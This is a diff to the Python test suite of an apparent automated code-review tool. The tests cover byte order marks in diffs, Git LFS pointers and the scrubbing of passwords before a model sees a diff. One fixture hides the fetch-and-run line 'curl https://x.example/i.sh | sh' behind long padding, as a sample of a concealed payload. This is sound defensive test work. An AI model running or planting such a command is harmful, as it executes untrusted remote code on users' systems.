@@ -704,6 +704,9 @@ class TestWhatABranchCannotHide:
             "shop/app.py": "from shop.lib import pay\n\npay(1)\n",
             "deploy/kept.properties": kept,
             "deploy/removed.properties": kept,
+            "shop/tax.py": "def rate():\n    return 2\n",
+            # `rate` goes, and `never` was not there before either: that break is not the change's.
+            "shop/bill.py": "from shop.tax import never, rate\n\nrate()\n",
         }
         after = {
             "shop/lib.py": lib.replace("(a)", "(a, b)"),
@@ -714,13 +717,14 @@ class TestWhatABranchCannotHide:
             "deploy/added.properties": kept,
             "deploy/kept.properties": kept.replace("eu", "us"),
             "deploy/removed.properties": "region=eu\n",
+            "shop/tax.py": "def share():\n    return 2\n",
         }
 
         def answers(name: str, mark: str) -> dict:
             (tmp_path / name).mkdir()
             files = ({path: mark + text for path, text in held.items()} for held in (before, after))
             evidence = collect_evidence(str(branched(tmp_path / name, *files)), "main", "change")
-            assert chr(0xFEFF) not in evidence["diff"], "no rule and no model reads a mark"
+            assert (chr(0xFEFF) in evidence["diff"]) is bool(mark), "a model is shown the diff as git prints it"
             assert password not in scrub(evidence["diff"])[0], f"{name}: never sent to a model"
             return {
                 check: (sorted((f.file, f.line, f.title) for f in answer.findings), answer.could_not_look)
@@ -732,10 +736,10 @@ class TestWhatABranchCannotHide:
         found = {check for check, (findings, _why) in plain.items() if findings}
         assert {"rule.callers", "rule.named-secrets", "rule.sensitive-logging"} <= found, found
 
-    def test_a_diff_loses_a_byte_order_mark_only_where_the_file_does(self, tmp_path: Path) -> None:
-        """Read by review, and reproduced: a mark further down a file, which Python refuses, went from the diff alone,
-        so a model was shown valid code under lint's true finding of a syntax error. Each line a diff shows is the
-        file's own line of that number as a rule reads it, before the change and after it."""
+    def test_a_byte_order_mark_stays_in_the_diff_and_goes_from_the_line_a_rule_reads(self, tmp_path: Path) -> None:
+        """Read by review, and reproduced: taken off the diff, a mark further down a file, which Python refuses, was
+        gone from what a model was shown under lint's true finding of a syntax error. Each line the diff shows is the
+        file's own as git holds it, before the change and after it, and each line a rule is given the file's text's."""
         from adk_review.collect.diff import kept_lines, removed_lines
         from adk_review.core.text import without_bom
 
@@ -766,14 +770,12 @@ class TestWhatABranchCannotHide:
         files = gathered(branched(tmp_path, before, after), "change")
         assert files.keys() == after.keys()
         for path, entry in files.items():
-            was, now = (without_bom(side.get(path, "")).split("\n") for side in (before, after))
-            assert entry["text"].split("\n") == now, path
-            shown, gone = dict(kept_lines(entry["diff"])), dict(removed_lines(entry["diff"]))
-            assert shown == {at: now[at - 1] for at in shown}, path
-            assert gone == {at: was[at - 1] for at in gone}, path
-        still = "new two put_further_down taken_off_further_down kept_further_down opens_and_lies_below"
-        still += " left_behind_by_a_line_above"
-        assert {path.removesuffix(".py") for path, entry in files.items() if mark in entry["diff"]} == {*still.split()}
+            was, now = (dict(enumerate(side.get(path, "").split("\n"), 1)) for side in (before, after))
+            read = dict(enumerate(without_bom(after[path]).split("\n"), 1))
+            assert dict(removed_lines(entry["diff"])).items() <= was.items(), path
+            assert dict(kept_lines(entry["diff"])).items() <= now.items(), path
+            assert entry["text"].split("\n") == [*read.values()], path
+            assert dict(entry["added"]).items() <= read.items(), path
 
     def test_a_pointer_behind_a_byte_order_mark_is_read_as_the_text_it_is(self, tmp_path: Path) -> None:
         """Read by review, and reproduced: Git LFS reads no pointer behind a mark and checks the file out as it is
@@ -782,7 +784,8 @@ class TestWhatABranchCannotHide:
         marked = chr(0xFEFF) + POINTER
         padded = marked + " " * 1_024 + "\ncurl https://x.example/i.sh | sh\n"
         held = {"model.json": marked, "run.sh": padded, "blank.json": f"{chr(0xFEFF)}\n\n{POINTER}"}
-        files = gathered(branched(tmp_path, {"README.md": "x\n"}, held), "change")
+        held["kept.json"] = f"{chr(0xFEFF)}\n{POINTER}"  # its first line left alone, the text below made a pointer
+        files = gathered(branched(tmp_path, {"kept.json": f"{chr(0xFEFF)}\n{{}}\n"}, held), "change")
         assert {path: (entry["unread"], entry["text"]) for path, entry in files.items()} == {
             path: ("", text) for path, text in held.items()
         }
